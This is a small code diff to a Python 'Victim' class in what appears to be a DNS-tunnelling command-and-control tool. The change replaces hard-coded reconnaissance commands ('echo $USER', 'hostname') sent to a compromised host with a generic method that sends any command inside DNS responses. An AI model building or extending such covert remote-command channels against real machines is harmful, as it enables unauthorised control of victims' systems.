@@ -1,5 +1,5 @@
 from objects.DNSQuery import DNSQuery
-
+from socket import socket
 
 class Victim:
 
@@ -7,20 +7,16 @@ class Victim:
     port: int
     username: str = None
     hostname: str = None
+    current_dnsquery: DNSQuery
 
     def __init__(self, ip_adress: str, port: int) -> None:
         self.ip_adress = ip_adress
         self.port = port
 
-    def getResponse(self, dnsquery: DNSQuery) -> bytes:
-        if dnsquery.isHelloQuery():
-            return dnsquery.generateResponse("echo $USER".encode())
+    def setCurrentQuery(self, current_dnsquery: DNSQuery) -> None:
+        self.current_dnsquery = current_dnsquery
 
-        if not self.username:
-            self.username = dnsquery.extractPayload()
-            return dnsquery.generateResponse("hostname".encode())
-
-        if not self.hostname:
-            self.hostname = dnsquery.extractPayload()
-
-        return dnsquery.generateResponse("TODO".encode())
+    def generateResponse(self, command: bytes) -> bytes:
+        assert self.current_dnsquery
+        return self.current_dnsquery.generateResponse(command)
+        
